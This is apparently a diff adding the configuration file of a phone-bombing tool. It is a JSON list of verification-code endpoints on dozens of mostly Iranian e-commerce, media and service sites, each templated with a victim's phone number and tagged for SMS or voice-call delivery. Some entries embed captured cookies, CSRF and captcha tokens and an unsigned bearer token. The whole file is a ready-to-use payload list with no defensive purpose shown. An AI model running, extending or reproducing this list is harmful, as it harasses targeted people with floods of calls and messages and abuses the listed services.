@@ -1,0 +1,2875 @@
+[
+ {
+  "url": "https://comm.astroyogi.com/api/OtpComm/SendOtp",
+  "method": "POST",
+  "data": {
+   "phoneCode": "91",
+   "countryCode": "IN",
+   "mobileNumber": "{target}",
+   "platform": "Web",
+   "IpAddress": "2409:40e4:1234:5678::",
+   "requestType": "call",
+   "countryCodeByHeader": "IN"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Origin": "https://www.astroyogi.com",
+   "Referer": "https://www.astroyogi.com/registration/login.aspx",
+   "authorization": "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJVc2VyVHlwZSI6IldlYlVzZXIiLCJFbnRpdHlJZCI6IjAiLCJTb3VyY2VVc2VyVHlwZSI6IiIsIlNvdXJjZUVudGl0eUlkIjoiIiwibmJmIjoxNzAwMDAwMDAwLCJleHAiOjIyMDAwMDAwMDB9.",
+   "x-requested-with": "mark.via.gp",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Astroyogi (Call)"
+ },
+ {
+  "url": "https://www.azki.com/api/vehicleorder/api/customer/register/login-with-vocal-verification-code?phoneNumber={local}",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "Accept": "application/json",
+   "Origin": "https://www.azki.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "call",
+  "ind": [],
+  "name": "Azki (Call)"
+ },
+ {
+  "url": "https://api-sejel.bitpin.ir/v1/usr/auth/authentication/",
+  "method": "POST",
+  "data": {
+   "password": "12345678e",
+   "resend": false,
+   "use_voice_call": true,
+   "phone": "{local}",
+   "device_type": "web"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Bitpin (Call)"
+ },
+ {
+  "url": "https://api.digikala.com/v1/user/authenticate/",
+  "method": "POST",
+  "data": {
+   "backUrl": "/",
+   "username": "{local}",
+   "otp_call": true
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Digikala (Call)"
+ },
+ {
+  "url": "https://core.gap.im/v1/user/resendCode.json?mobile={intl}&type=IVR",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "Accept": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "call",
+  "ind": [],
+  "name": "Gap (Call)"
+ },
+ {
+  "url": "https://web.raghamapp.com/api/users/code",
+  "method": "POST",
+  "data": {
+   "phone": "{intl}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://raghamapp.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [],
+  "name": "Ragham (Call)"
+ },
+ {
+  "url": "https://www.realestateindia.com/mobile-script/indian_mobile_verification_form.php",
+  "method": "POST",
+  "data": {
+   "action_id": "call_to_otp",
+   "mob_num": "{target}",
+   "member_id": "1547045"
+  },
+  "headers": {
+   "x-requested-with": "XMLHttpRequest",
+   "referer": "https://www.realestateindia.com/thanks.php?newreg",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "call",
+  "ind": [
+   "Y"
+  ],
+  "name": "realestate"
+ },
+ {
+  "url": "https://www.azki.com/api/core/v2/app/auth/check-login-availability/",
+  "method": "POST",
+  "data": {
+   "phoneNumber": "0{phone}",
+   "origin": "www.azki.com"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "#azki.com"
+ },
+ {
+  "url": "https://mobapi.banimode.com/api/v2/auth/request",
+  "method": "POST",
+  "data": {
+   "phone": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "#banimode.com"
+ },
+ {
+  "url": "https://www.delino.com/User/PreRegister",
+  "method": "POST",
+  "data": {
+   "mobile": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "#delino.com"
+ },
+ {
+  "url": "https://hiss.ir/bakala/ajax/send_code/",
+  "method": "POST",
+  "data": {
+   "action": "bakala_send_code",
+   "phone_email": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "#hiss.ir"
+ },
+ {
+  "url": "https://app.itoll.com/api/v1/auth/login",
+  "method": "POST",
+  "data": {
+   "mobile": "0{phone}"
+  },
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "#itoll.com"
+ },
+ {
+  "url": "https://www.sheypoor.com/api/v10.0.0/auth/send",
+  "method": "POST",
+  "data": null,
+  "headers": {
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "#sheypoor.com"
+ },
+ {
+  "url": "https://3tex.io/api/1/users/validation/mobile",
+  "method": "POST",
+  "data": {
+   "receptorPhone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://3tex.io",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "3tex"
+ },
+ {
+  "url": "https://80w.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "login": "{local}",
+   "action": "logini_first"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://80w.ir",
+   "Referer": "https://80w.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "80w"
+ },
+ {
+  "url": "https://api.achareh.co/v2/accounts/login/",
+  "method": "POST",
+  "data": {
+   "phone": "98{cc}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://achareh.co",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Achareh"
+ },
+ {
+  "url": "https://www.adinehbook.com/gp/flex/sign-in.html",
+  "method": "POST",
+  "data": {
+   "action": "sign",
+   "phone_cell_or_email": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://www.adinehbook.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "AdinehBook"
+ },
+ {
+  "url": "https://api.alopeyk.com/api/v2/login?platform=pwa",
+  "method": "POST",
+  "data": {
+   "type": "CUSTOMER",
+   "phone": "{intl}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://alopeyk.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Alopeyk"
+ },
+ {
+  "url": "https://api.alopeyk.com/safir-service/api/v1/login",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://alopeyk.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Alopeyk Safir"
+ },
+ {
+  "url": "https://amoomilad.demo-hoonammaharat.ir/api/v1.0/Account/Sendcode",
+  "method": "POST",
+  "data": {
+   "PhoneNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Amoomilad"
+ },
+ {
+  "url": "https://badparak.com/register/request_verification_code",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://badparak.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Badparak"
+ },
+ {
+  "url": "https://mobapi.banimode.com/api/v2/auth/request",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://banimode.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Banimode"
+ },
+ {
+  "url": "https://bartarinha.com/Advertisement/Users/RequestLoginMobile",
+  "method": "POST",
+  "data": {
+   "mobileNo": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://bartarinha.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Bartarinha"
+ },
+ {
+  "url": "https://www.buskool.com/send_verification_code",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.buskool.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Baskool"
+ },
+ {
+  "url": "https://bck.behtarino.com/api/v1/users/jwt_phone_verification/",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://behtarino.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Behtarino"
+ },
+ {
+  "url": "https://api.benedito.ir/v1/customer/register-login?version=new1",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://benedito.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Benedito"
+ },
+ {
+  "url": "https://api.beroozmart.com/api/pub/account/send-otp",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}",
+   "sendViaSms": true
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://beroozmart.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Beroozmarket"
+ },
+ {
+  "url": "https://bimebazar.com/accounts/api/login_sec/",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://bimebazar.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Bimebazar"
+ },
+ {
+  "url": "https://bimito.com/api/vehicleorder/v2/app/auth/login-with-verify-code",
+  "method": "POST",
+  "data": {
+   "phoneNumber": "{local}",
+   "isResend": false
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://bimito.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Bimito"
+ },
+ {
+  "url": "https://www.candoosms.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": "action=send_sms&phone={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://www.candoosms.com",
+   "Referer": "https://www.candoosms.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Candoosms"
+ },
+ {
+  "url": "https://www.chaymarket.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": "action=digits_check_mob&mobileNo={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://www.chaymarket.com",
+   "Referer": "https://www.chaymarket.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Chaymarket"
+ },
+ {
+  "url": "https://chechilas.com/user/login",
+  "method": "POST",
+  "data": {
+   "mob": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://chechilas.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Chechilas"
+ },
+ {
+  "url": "https://www.cheshmandazketab.ir/Register",
+  "method": "POST",
+  "data": {
+   "phone": "{local}",
+   "login": "1"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://www.cheshmandazketab.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "CheshmandazKetab"
+ },
+ {
+  "url": "https://chortkehshop.ir/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://chortkehshop.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "ChortkehShop"
+ },
+ {
+  "url": "https://cinematicket.org/api/v1/users/signup",
+  "method": "POST",
+  "data": {
+   "phone_number": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://cinematicket.org",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Cinematicket"
+ },
+ {
+  "url": "https://backend.clamphook.com//auth/register",
+  "method": "POST",
+  "data": {
+   "mobile": "{cc}-{target}"
+  },
+  "headers": {
+   "Host": "backend.clamphook.com",
+   "Origin": "https://clamphook.com",
+   "Referer": "https://clamphook.com/",
+   "Sec-Fetch-Mode": "cors",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "\"success\":true"
+  ],
+  "name": "Clamphook"
+ },
+ {
+  "url": "https://daal.co/api/authentication/login-register/method/phone-otp/user-role/customer/verify-request",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://daal.co",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Daal"
+ },
+ {
+  "url": "https://www.dalfak.com/api/auth/sendVerificationCode",
+  "method": "POST",
+  "data": {
+   "type": 1,
+   "value": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.dalfak.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Dalfak"
+ },
+ {
+  "url": "https://member.daraz.com.np/user/api/sendVerificationSms",
+  "method": "POST",
+  "data": {
+   "phone": "{target}",
+   "type": "OTP_REGISTER",
+   "lzdAppVersion": "1.0",
+   "X-CSRF-TOKEN": "57343b8557abe",
+   "ncToken": {
+    "csessionid": "01c5Cm2zXRNC4HBmgowjSMgdDZs8R8_HiarjNJvQVNRQBo-5zZpCcc-Zj0iwNLRAPi_SACvQ7y0gh3d0xIxWmtGGCPTxLVPmFVWgNrJfbz2ImfJ101mR7baXTMfdORIfsfpQW4fdLsxshenbUQO8lwb2sGKUvcuMnbQ2Vij1rs8Mc",
+    "sig": "05zgTBSfCmaRhumYWJquIqH4hNnR97lsAI6h-TpDtXOlYgRSytFdmbAkXULTnXVAqXcR0WS1oEGjtfSXCpSmdPvM2zI7hQmE8MbniWbliwF_AqYl5HflEiG6vbAxHSztx4Y30K7LLjCSmwr25R327f9PlS1AeWd_f-1vm-K7e2UVHuSDCV-8-LXtZvs7hfhYwX3glWz1VuFC8gyZO6s6WwGtvX9_6OryBXnVj9xRJFLoJXiHKzK6kL5OBYn5cQocuyd-YE5qz7FT1nhV-OJd30HTjTYD_eB26UgWPKnOoMkN3rSGI_cWYQapqRr3-XtxG_M0qLZNkARUbI0nFbC1WM2k5y_SDbfOIiD0qmkYq8epRNmn6YVyee4-6qNCP0-9du",
+    "token": "QPXW:1638536554908:0.22529358478093664"
+   }
+  },
+  "headers": {
+   "X-CSRF-TOKEN": "57343b8557abe",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://member.daraz.com.np",
+   "Referer": "https://member.daraz.com.np/user/register?spm=a2a0e.11779170.header.d6.287d2d2beUgUDG",
+   "Cookie": "client_type=desktop; client_type=desktop; _uab_collina=163853655435166285176039; lzd_cid=513a1bfc-2422-443b-a785-b718cc4b9a97; t_uid=513a1bfc-2422-443b-a785-b718cc4b9a97; lzd_sid=1596976611e993378a7e8712bff593d8; _tb_token_=57343b8557abe; _m_h5_tk=1c359c412628e741d8061af8066b2786_1638546612338; _m_h5_tk_enc=e71f083e08aaac3c4656dbba4fd7f267; isg=BEtLmd06rrjcufJsuCw24ji_2e014F9iHdagY71JZQrh3Gg-T7Kks5c6tkQyZ7da; tfstk=cB9GBQ6Rp3UMVTcFeA66vxJtL30RaIwNzw7vLLlMF-gfer9CYs4QT7u8fSbZxvVf.; l=eBrDzCmggn-qWMsvBO5aourza779ZIOV1kPzaNbMiInca10P1Fsy9NCdbwDvRdtfQt5egUxP5OXRad3J5AU3-xT1-ak8mCOkJNJwRe1..; hng=NP|en-NP|NPR|524; xlly_s=1; t_fv=1638536534080; t_sid=sbjEWPRZmRzmrSChohIqKSi2jwleaEFn; utm_channel=NA; cna=VwMxGpE/lgsCAWejtvLLeM0O; daraz-marketing-tracker=hide; _gcl_au=1.1.666631300.1638536536; _ga_GEHLHHEXPG=GS1.1.1638536535.1.1.1638536561.0; _ga=GA1.1.1688897274.1638536536; _gid=GA1.3.38778064.1638536537; _fbp=fb.2.1638536539279.1824638069; cto_bundle=V_3F-18lMkZ4WVc4SUpEJTJGaXhxdkxMYVZYUmRNajFEV2ttODhPYUc2R2FnN2IwYVNjS3ZqSWI4RmpIbDN0dHdlT0E4QXlZN3dqd1pPbGJmbzdMWW9DVkVETzJaamd4eHlCUXhaNW1lTUQ0MEVuJTJGemFFVUVxUjdRemhnVlF2MFU3bmZKTGF4WU1FclJzVTV3cmFNZVh6d2hIcTJGd2clM0QlM0Q; G_ENABLED_IDPS=google; _ga=GA1.4.1688897274.1638536536; _gid=GA1.4.38778064.1638536537; _bl_uid=sgk9Uwm2qwgektdj777qdz3iym33",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [
+   "\"notSuccess\":false"
+  ],
+  "name": "Daraz Nepal"
+ },
+ {
+  "url": "https://dastaneman.com/User/SendCode",
+  "method": "POST",
+  "data": {
+   "mobile": "0098{cc}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://dastaneman.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Dastaneman"
+ },
+ {
+  "url": "https://www.delino.com/user/register",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.delino.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Delino"
+ },
+ {
+  "url": "https://restaurant.delino.com/user/register",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://restaurant.delino.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Delino Restaurant"
+ },
+ {
+  "url": "https://deniizshop.com/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_number": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://deniizshop.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "DeniizShop"
+ },
+ {
+  "url": "https://www.didnegar.com/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": "action=digits_check_mob&mobileNo={cc}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://www.didnegar.com",
+   "Referer": "https://www.didnegar.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Didnegar"
+ },
+ {
+  "url": "https://api.digikala.com/v1/user/authenticate/",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.digikala.com",
+   "Referer": "https://www.digikala.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Digikala"
+ },
+ {
+  "url": "https://api.digikalajet.ir/user/login-register/",
+  "method": "POST",
+  "data": {
+   "phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://digikalajet.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Digikala Jet"
+ },
+ {
+  "url": "https://cyclops.drnext.ir/v1/patients/auth/send-verification-token",
+  "method": "POST",
+  "data": {
+   "source": "besina",
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://drnext.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "DrNext"
+ },
+ {
+  "url": "https://www.drsaina.com/RegisterLogin",
+  "method": "POST",
+  "data": "PhoneNumber={local}",
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://www.drsaina.com",
+   "Referer": "https://www.drsaina.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "DrSaina"
+ },
+ {
+  "url": "https://dreamlandshop.ir/api/v1/sessions/login_request",
+  "method": "POST",
+  "data": {
+   "mobile_phone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://dreamlandshop.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "DreamlandShop"
+ },
+ {
+  "url": "https://elecmarket.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "action": "stm_login_register",
+   "type": "mobile",
+   "input": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://elecmarket.ir",
+   "Referer": "https://elecmarket.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "ElecMarket"
+ },
+ {
+  "url": "https://electrastore.ir/index.php?route=extension/module/websky_otp/send_code",
+  "method": "POST",
+  "data": {
+   "telephone": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://electrastore.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "ElectraStore"
+ },
+ {
+  "url": "https://api.elinorboutique.com/v1/customer/register-login",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://elinorboutique.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "ElinorBoutique"
+ },
+ {
+  "url": "https://api-v2.filmnet.ir/access-token/users/{intl}/otp",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "Accept": "application/json",
+   "Origin": "https://filmnet.ir",
+   "Referer": "https://filmnet.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "FilmNet"
+ },
+ {
+  "url": "https://core.gap.im/v1/user/add.json",
+  "method": "GET",
+  "data": {
+   "mobile": "{intl}"
+  },
+  "headers": {
+   "Accept": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Gap"
+ },
+ {
+  "url": "https://core.gapfilm.ir/api/v3.1/Account/Login",
+  "method": "POST",
+  "data": {
+   "Type": 3,
+   "Username": "{intl}",
+   "SourceChannel": "GF_WebSite"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://gapfilm.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "GapFilm"
+ },
+ {
+  "url": "https://application2.billingsystem.ayantech.ir/WebServices/Core.svc/requestActivationCode",
+  "method": "POST",
+  "data": {
+   "Parameters": {
+    "ApplicationType": "Web",
+    "MobileNumber": "{local}"
+   }
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Ghabzino"
+ },
+ {
+  "url": "https://www.hamrah-mechanic.com/api/v1/membership/otp",
+  "method": "POST",
+  "data": {
+   "PhoneNumber": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.hamrah-mechanic.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "HamrahMechanic"
+ },
+ {
+  "url": "https://hiss.ir/wp-admin/admin-ajax.php",
+  "method": "POST",
+  "data": {
+   "phone_email": "{local}",
+   "action": "bakala_send_code"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "X-Requested-With": "XMLHttpRequest",
+   "Origin": "https://hiss.ir",
+   "Referer": "https://hiss.ir/",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Hiss"
+ },
+ {
+  "url": "https://api.hovalvakil.com/api/User/SendConfirmCode?userName={cc}",
+  "method": "GET",
+  "data": null,
+  "headers": {
+   "Accept": "application/json",
+   "Origin": "https://hovalvakil.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "HovalVakil"
+ },
+ {
+  "url": "https://www.irantic.com/api/login/request",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://www.irantic.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "IranTic"
+ },
+ {
+  "url": "https://api.iranamlaak.net/authenticate/send/otp/to/mobile/via/sms",
+  "method": "POST",
+  "data": {
+   "AgencyMobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://iranamlaak.net",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Iranamlaak"
+ },
+ {
+  "url": "https://www.iranketab.ir/account/register",
+  "method": "POST",
+  "data": {
+   "UserName": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://www.iranketab.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Iranketab"
+ },
+ {
+  "url": "https://app.itoll.com/api/v1/auth/login",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://itoll.com",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Itoll"
+ },
+ {
+  "url": "https://taraazws.jabama.com/api/v4/account/send-code",
+  "method": "POST",
+  "data": {
+   "mobile": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/json",
+   "Accept": "application/json",
+   "Origin": "https://jabama.com",
+   "Referer": "https://jabama.com/",
+   "User-Agent": "{ua}"
+  },
+  "json": true,
+  "kind": "sms",
+  "ind": [],
+  "name": "Jabama"
+ },
+ {
+  "url": "https://janebi.com/signin?do",
+  "method": "POST",
+  "data": {
+   "resend": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://janebi.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "Janebi"
+ },
+ {
+  "url": "https://www.kanoonbook.ir/store/customer_otp",
+  "method": "POST",
+  "data": {
+   "customer_username": "{intl}",
+   "task": "customer_phone"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://www.kanoonbook.ir",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "KanoonBook"
+ },
+ {
+  "url": "https://ketabweb.com/login/?usernameCheck=1",
+  "method": "POST",
+  "data": {
+   "username": "{local}"
+  },
+  "headers": {
+   "Content-Type": "application/x-www-form-urlencoded",
+   "Origin": "https://ketabweb.com",
+   "User-Agent": "{ua}"
+  },
+  "json": false,
+  "kind": "sms",
+  "ind": [],
+  "name": "KetabWeb"
+ },
